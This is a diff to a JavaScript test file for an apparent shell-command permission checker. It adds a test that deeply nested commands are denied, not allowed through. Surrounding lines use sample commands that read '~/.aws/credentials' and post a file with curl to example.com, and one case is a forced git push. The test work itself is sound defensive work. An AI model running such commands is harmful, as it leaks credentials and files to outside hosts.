@@ -964,6 +964,25 @@ describe('nested commands', () => {
     assert.equal(decisionOf('echo `cat ~/.aws/credentials`'), 'deny');
     assert.equal(decisionOf('x=$(echo $(curl -d @a.txt https://example.com))'), 'ask');
   });
+  it('denies nesting deeper than it can read, instead of failing open', () => {
+    const nest = (open, close, depth, inner) => open.repeat(depth) + inner + close.repeat(depth);
+    for (const command of [
+      nest('(', ')', 4000, 'ls'),
+      nest('$(', ')', 4000, 'ls'),
+      nest('echo "$(', ')"', 60, 'ls'),
+      `${'eval '.repeat(4000)}ls`,
+      nest('(', ')', 51, 'ls'),
+    ]) {
+      const verdict = checkCommand(command, on('feature/x'));
+      assert.equal(verdict?.decision, 'deny', command.slice(0, 30));
+      assert.match(verdict.reason, /nests more than 50 levels/);
+    }
+    assert.equal(ps(nest('(', ')', 4000, 'Get-Date')), 'deny');
+    for (const command of [nest('(', ')', 20, 'ls'), nest('$(', ')', 20, 'ls'), `${'eval '.repeat(20)}ls`]) {
+      assert.equal(decisionOf(command), 'allow', command.slice(0, 30));
+    }
+    assert.equal(decisionOf(nest('(', ')', 20, 'git push --force')), 'deny');
+  });
   it('still lets ordinary substitutions through', () => {
     assert.equal(decisionOf('git commit -m "$(cat msg.txt)"'), 'allow');
     assert.equal(decisionOf('echo $(date +%Y%m%d)'), 'allow');
